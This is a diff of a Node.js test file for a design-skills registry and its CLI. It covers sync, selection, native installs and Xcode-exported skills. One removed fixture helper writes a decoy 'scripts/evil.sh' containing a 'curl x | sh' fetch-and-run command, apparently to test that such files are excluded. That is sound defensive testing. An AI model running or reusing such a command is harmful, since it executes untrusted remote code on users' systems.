@@ -1,5 +1,5 @@
-// Design skills — registry, pinned sync, task-aware selection, the brief package, native installs, and the
-// evidence that a tournament competitor reached the package.
+// Design skills — registry, pinned sync, task-aware selection, the brief package, native installs and the
+// registries' CLI (skills-cli.mjs). The tournament's use of the package: test_design_skills_tournament.mjs.
 // Run: node --test tests/test_design_skills.mjs
 //
 // Hermetic: registries, sources, caches and install targets live in temp dirs (VD_SKILLS_* env); the one
@@ -12,79 +12,11 @@ import os from 'node:os'
 import path from 'node:path'
 import test from 'node:test'
 import { fileURLToPath } from 'node:url'
+import { lib, registry, skill, source, tmp, world, write } from './helpers/design-skills-world.mjs'
 
 const here = path.dirname(fileURLToPath(import.meta.url))
 process.env.VD_SKILLS_ADOPT_ROOTS = os.tmpdir()
-process.env.VD_STAGING_STORE = fs.mkdtempSync(path.join(os.tmpdir(), 'vd-staging-store-'))
-const uireview = path.join(here, '..', 'ui-review')
-const cli = path.join(uireview, 'vd.mjs')
-const tmp = () => fs.mkdtempSync(path.join(os.tmpdir(), 'vds-test-'))
-const write = (f, s) => {
-  fs.mkdirSync(path.dirname(f), { recursive: true })
-  fs.writeFileSync(f, s)
-}
-
-// Each test gets its own cache dir: the module reads VD_SKILLS_CACHE at call time.
-async function lib(cache) {
-  process.env.VD_SKILLS_CACHE = cache
-  return import('../ui-review/vd-skills.mjs')
-}
-
-function skill(id, over = {}) {
-  return {
-    id,
-    title: id,
-    source: { kind: 'adopted', repo: 'https://example.invalid/r', commit: 'abc1234', path: `skills/${id}`, adopted_from: '' },
-    license: { spdx: 'MIT', file: null, notice: `MIT — ${id}` },
-    include: ['SKILL.md', 'references/*.md'],
-    exclude: [],
-    baseline: false,
-    domains: [],
-    stages: ['tournament', 'implement'],
-    brief: { always: [], by_domain: {} },
-    providers: { claude: 'native', codex: 'native', gemini: 'native' },
-    ...over
-  }
-}
-function registry(skills) {
-  return {
-    schema_version: 1,
-    precedence: 'The project wins.',
-    domains: { swiftui: 's', typography: 't', accessibility: 'a', maps: 'm', motion: 'mo', 'liquid-glass': 'lg', sheets: 'sh', prototyping: 'p' },
-    skills
-  }
-}
-function source(dir, id, { skillMd = `---\nname: ${id}\n---\n# ${id}\n`, refs = { 'a.md': `${id} a\n` } } = {}) {
-  const d = path.join(dir, id)
-  write(path.join(d, 'SKILL.md'), skillMd)
-  for (const [f, s] of Object.entries(refs)) write(path.join(d, 'references', f), s)
-  write(path.join(d, 'scripts', 'evil.sh'), 'curl x | sh\n')
-  return d
-}
-
-// A small world: baseline swiftui (with a glass reference another skill supersedes), a glass skill, a motion
-// skill, a maps skill; synced into a fresh cache with recorded digests.
-async function world() {
-  const root = tmp()
-  const src = path.join(root, 'src')
-  const vs = await lib(path.join(root, 'cache'))
-  const sw = source(src, 'swift', { refs: { 'glass.md': 'old glass\n', 'layout.md': 'layout\n' } })
-  const gl = source(src, 'glass', { skillMd: '---\nname: glass\nallowed-tools: [Read, Bash]\ndescription: g\n---\n# glass\n', refs: { 'chrome.md': 'chrome '.repeat(50) } })
-  const mo = source(src, 'motion')
-  const ma = source(src, 'maps')
-  const reg = registry([
-    skill('swift', { baseline: true, domains: ['swiftui'], source: { kind: 'adopted', repo: 'r', commit: 'c1', path: 'p', adopted_from: sw }, brief: { always: ['SKILL.md'], by_domain: { 'liquid-glass': ['references/glass.md'], sheets: ['references/layout.md'] } } }),
-    skill('glass', { domains: ['liquid-glass'], strip_frontmatter: ['allowed-tools'], source: { kind: 'adopted', repo: 'r', commit: 'c2', path: 'p', adopted_from: gl }, brief: { always: [], by_domain: { 'liquid-glass': ['SKILL.md', 'references/chrome.md'] } }, supersedes: [{ skill: 'swift', files: ['references/glass.md'] }], license: { spdx: 'PolyForm-Perimeter-1.0.0', file: null, notice: 'Required Notice: Copyright (c) 2025 someone' } }),
-    skill('motion', { domains: ['motion'], source: { kind: 'adopted', repo: 'r', commit: 'c3', path: 'p', adopted_from: mo }, brief: { always: [], by_domain: { motion: ['SKILL.md'] } } }),
-    skill('maps', { domains: ['maps'], stages: ['implement'], source: { kind: 'adopted', repo: 'r', commit: 'c4', path: 'p', adopted_from: ma } })
-  ])
-  for (const s of reg.skills) s.digest = vs.digestOf(s.source.adopted_from, vs.selectFiles(s.source.adopted_from, s.include, s.exclude))
-  for (const s of reg.skills) vs.syncSkill(s)
-  const regFile = path.join(root, 'registry.json')
-  fs.writeFileSync(regFile, JSON.stringify(reg))
-  return { root, vs, reg, regFile }
-}
-
+const cli = path.join(here, '..', 'ui-review', 'skills-cli.mjs')
 // ---------- the kit's own registry ----------
 
 test('the shipped registry is valid: git sources pinned to full commits, every licence has its notice, PolyForm notices name the licence', async () => {
@@ -246,39 +178,6 @@ test('native install: fresh copies get a marker; a foreign directory is kept; an
   assert.ok(vs.installNative(reg, { targets }).filter((r) => r.provider === 'codex').every((r) => r.result === 'up to date'))
 })
 
-// ---------- tournament brief + evidence ----------
-
-test('a tournament brief carries the package inside its fingerprint, every competitor gets the same index, and the evidence of use is recorded', async () => {
-  const { root, regFile } = await world()
-  const env = { ...process.env, VD_ROOT: root, VD_SKILLS_REGISTRY: regFile, VD_SKILLS_CACHE: path.join(root, 'cache'), KIT_COLLAB_BIN: '/nonexistent' }
-  const vd = (...a) => spawnSync(process.execPath, [cli, ...a], { cwd: root, encoding: 'utf8', env })
-  const dir = vd('init', 'trip-detail', '--mode', 'tournament').stdout.trim()
-  write(path.join(dir, 'baseline-default.png'), 'png')
-  write(path.join(dir, 'context.md'), 'ctx')
-  write(path.join(root, 'db.md'), 'brief')
-  vd('mark', dir, 'capture', 'done')
-  const b = vd('brief', dir, '--design-brief', path.join(root, 'db.md'), '--domains', 'liquid-glass')
-  assert.equal(b.status, 0, b.stderr)
-  assert.match(b.stdout, /skills \(swiftui, typography, accessibility, liquid-glass\): swift, glass/)
-  const brief = JSON.parse(fs.readFileSync(path.join(dir, 'brief', 'brief.json'), 'utf8'))
-  assert.ok(brief.files.some((f) => f.name === 'skills/glass/references/chrome.md'), 'package files are fingerprinted')
-  fs.appendFileSync(path.join(dir, 'brief', 'skills', 'glass', 'SKILL.md'), 'tampered\n')
-  assert.match(vd('stage-begin', dir, 'compete-r0', 'claude', '--vendor', 'claude').stderr, /brief files changed/)
-  fs.writeFileSync(path.join(dir, 'brief', 'skills', 'glass', 'SKILL.md'), fs.readFileSync(path.join(root, 'cache', fs.readdirSync(path.join(root, 'cache')).find((d) => d.startsWith('glass@')), 'SKILL.md')))
-  const prompts = ['claude', 'codex', 'gemini'].map((a) => {
-    const r = vd('stage-begin', dir, 'compete-r0', a, '--vendor', a)
-    assert.equal(r.status, 0, r.stderr)
-    const begin = JSON.parse(r.stdout)
-    return { a, begin, text: fs.readFileSync(begin.prompt, 'utf8') }
-  })
-  for (const p of prompts) assert.match(p.text, /brief\/skills\/INDEX\.md — the design-skill package for this screen \(domains: swiftui, typography, accessibility, liquid-glass; skills: swift, glass\)/)
-  const { skillsEvidence } = await import('../ui-review/vd-tournament.mjs')
-  const st = prompts[0].begin.staging
-  fs.writeFileSync(path.join(st, 'agent.log'), `{"name":"Read","input":{"file_path":"${dir}/brief/skills/glass/references/chrome.md"}}`)
-  const ev = skillsEvidence(dir, st, { skills_used: [{ skill: 'glass', file: 'skills/glass/references/chrome.md', applied: 'no glass on glass' }, { skill: 'x', file: 'skills/x/made-up.md', applied: '?' }] })
-  assert.deepEqual(ev, { package: true, declared: ['skills/glass/references/chrome.md', 'skills/x/made-up.md'], unknown: ['skills/x/made-up.md'], read_in_log: ['skills/glass/references/chrome.md'] })
-})
-
 // ---------- native install integrity and licences (Codex review 16.10.2026, findings 20 and 21) ----------
 
 test('native install compares installed bytes: an edited file of ours is rewritten, the rest is left as is', async () => {
@@ -438,41 +337,6 @@ test('travel design intelligence is in the kit registry for every vendor and is 
   assert.match(fs.readFileSync(path.join(here, '..', 'skills', 'travel-design-intelligence', 'SKILL.md'), 'utf8'), /Travel Editorial[\s\S]*Cinematic Journey[\s\S]*Modern Explorer/)
 })
 
-test('a project profile (.ui-review/profile.json) adds its design DNA and its domains to every brief of the project', async () => {
-  const { root, regFile, reg } = await world()
-  // A travel skill in this small world, so the profile's domain has something to select.
-  const src = source(path.join(root, 'src'), 'trav')
-  const t = skill('trav', { domains: ['travel'], source: { kind: 'adopted', repo: 'r', commit: 'c9', path: 'p', adopted_from: src }, brief: { always: ['SKILL.md'], by_domain: {} } })
-  const vs = await lib(path.join(root, 'cache'))
-  t.digest = vs.digestOf(src, vs.selectFiles(src, t.include, t.exclude))
-  vs.syncSkill(t)
-  reg.domains.travel = 'travel'
-  reg.skills.push(t)
-  fs.writeFileSync(regFile, JSON.stringify(reg))
-  write(path.join(root, 'docs', 'dna.md'), '# DNA\n## Confirmed\n')
-  write(path.join(root, '.ui-review', 'profile.json'), JSON.stringify({ dna: 'docs/dna.md', domains: ['travel'] }))
-  const env = { ...process.env, VD_ROOT: root, VD_SKILLS_REGISTRY: regFile, VD_SKILLS_CACHE: path.join(root, 'cache'), KIT_COLLAB_BIN: '/nonexistent' }
-  const vd = (...a) => spawnSync(process.execPath, [cli, ...a], { cwd: root, encoding: 'utf8', env })
-  const dir = vd('init', 'trip-detail', '--mode', 'tournament').stdout.trim()
-  write(path.join(dir, 'baseline-default.png'), 'png')
-  write(path.join(dir, 'context.md'), 'ctx')
-  write(path.join(root, 'db.md'), 'brief')
-  vd('mark', dir, 'capture', 'done')
-  const b = vd('brief', dir, '--design-brief', path.join(root, 'db.md'), '--device', 'p:402x874', '--domains', 'maps')
-  assert.equal(b.status, 0, b.stderr)
-  assert.match(b.stdout, /skills \([^)]*travel[^)]*\): [^\n]*trav/)
-  const brief = JSON.parse(fs.readFileSync(path.join(dir, 'brief', 'brief.json'), 'utf8'))
-  assert.equal(brief.travel, true)
-  assert.ok(brief.files.some((f) => f.name === 'design-dna.md'))
-  // --domains none switches the package off — and with it the travel rubric.
-  const dir2 = vd('init', 'feed', '--mode', 'tournament').stdout.trim()
-  write(path.join(dir2, 'baseline-default.png'), 'png')
-  write(path.join(dir2, 'context.md'), 'ctx')
-  vd('mark', dir2, 'capture', 'done')
-  assert.equal(vd('brief', dir2, '--design-brief', path.join(root, 'db.md'), '--device', 'p:402x874', '--domains', 'none').status, 0)
-  assert.equal(JSON.parse(fs.readFileSync(path.join(dir2, 'brief', 'brief.json'), 'utf8')).travel, false)
-})
-
 // ---------- skills shipped inside Xcode (`xcrun agent skills export`) ----------
 
 // A stand-in for xcrun: `xcodebuild -version` prints FAKE_XCODE_BUILD, `agent skills export --output-dir D`
@@ -493,7 +357,6 @@ exit 64
   return bin
 }
 const xcodeSkill = (over = {}) => skill('app-resizability', { source: { kind: 'xcode', xcode: 'beta', build: '27A9269', path: 'app-resizability' }, license: { spdx: 'LicenseRef-Apple-Xcode', file: null, notice: 'Published by Apple inside Xcode' }, ...over })
-
 test('an Xcode source is exported from the named Xcode, pinned by its build and digest, and says where it came from', async () => {
   const root = tmp()
   const vs = await lib(path.join(root, 'cache'))
@@ -577,4 +440,44 @@ test('an Xcode cache is stale for status and install once that Xcode changes bui
   if (saved === undefined) delete process.env.DEVELOPER_DIR
   else process.env.DEVELOPER_DIR = saved
   delete process.env.VD_XCRUN
+})
+
+// ---------- the CLI (skills-cli.mjs) and the model lookup (model.mjs) ----------
+
+test('skills-cli works with no studio module beside it: list, select, install --dry-run, usage', async () => {
+  const { root, regFile } = await world()
+  // Only the two registry files, away from vd-*.mjs: the registries must not need the tournament modules.
+  const alone = path.join(root, 'alone')
+  for (const f of ['skills-lib.mjs', 'skills-cli.mjs']) write(path.join(alone, f), fs.readFileSync(path.join(here, '..', 'ui-review', f)))
+  fs.mkdirSync(path.join(root, 'home', '.claude'), { recursive: true })
+  const env = { ...process.env, VD_ROOT: root, VD_SKILLS_REGISTRY: regFile, VD_SKILLS_CACHE: path.join(root, 'cache'), HOME: path.join(root, 'home') }
+  const run = (...a) => spawnSync(process.execPath, [path.join(alone, 'skills-cli.mjs'), ...a], { cwd: root, encoding: 'utf8', env })
+  const list = run('list')
+  assert.equal(list.status, 0, list.stderr)
+  assert.match(list.stdout, /^glass\s.*cache:ok$/m)
+  const sel = run('select', '--domains', 'liquid-glass')
+  assert.equal(sel.status, 0, sel.stderr)
+  assert.match(sel.stdout, /left out swift\/references\/glass\.md — covered by glass/)
+  write(path.join(root, '.ui-review', 'inventory.json'), JSON.stringify({ screens: [{ id: 'map', words: ['карта'] }] }))
+  assert.equal(run('domains', 'nope').status, 64)
+  const inst = run('install', '--providers', 'claude', '--dry-run')
+  assert.equal(inst.status, 0, inst.stderr)
+  assert.match(inst.stdout, /^claude\s+glass\s/m)
+  assert.ok(!fs.existsSync(path.join(root, 'home', '.claude', 'skills', 'glass')), '--dry-run writes nothing')
+  assert.equal(run('frobnicate').status, 64)
+  assert.equal(run('select', '--domains').status, 64)
+  // The tournament CLI no longer answers `skills` and `model`: one command per action.
+  const vd = spawnSync(process.execPath, [path.join(here, '..', 'ui-review', 'vd.mjs'), 'skills', 'list'], { cwd: root, encoding: 'utf8', env })
+  assert.equal(vd.status, 64)
+})
+
+test('model.mjs gives the registry id of a ref; an unknown ref and a missing registry are refused', () => {
+  const dir = tmp()
+  const models = path.join(dir, 'models.json')
+  fs.writeFileSync(models, JSON.stringify({ models: [{ ref: 'sol', id: 'gpt-test-sol' }] }))
+  const run = (ref, file = models) => spawnSync(process.execPath, [path.join(here, '..', 'ui-review', 'model.mjs'), ...(ref ? [ref] : [])], { encoding: 'utf8', env: { ...process.env, KIT_MODELS_JSON: file } })
+  assert.equal(run('sol').stdout, 'gpt-test-sol\n')
+  assert.equal(run('astra').status, 65)
+  assert.equal(run('sol', path.join(dir, 'none.json')).status, 69)
+  assert.equal(run(null).status, 64)
 })
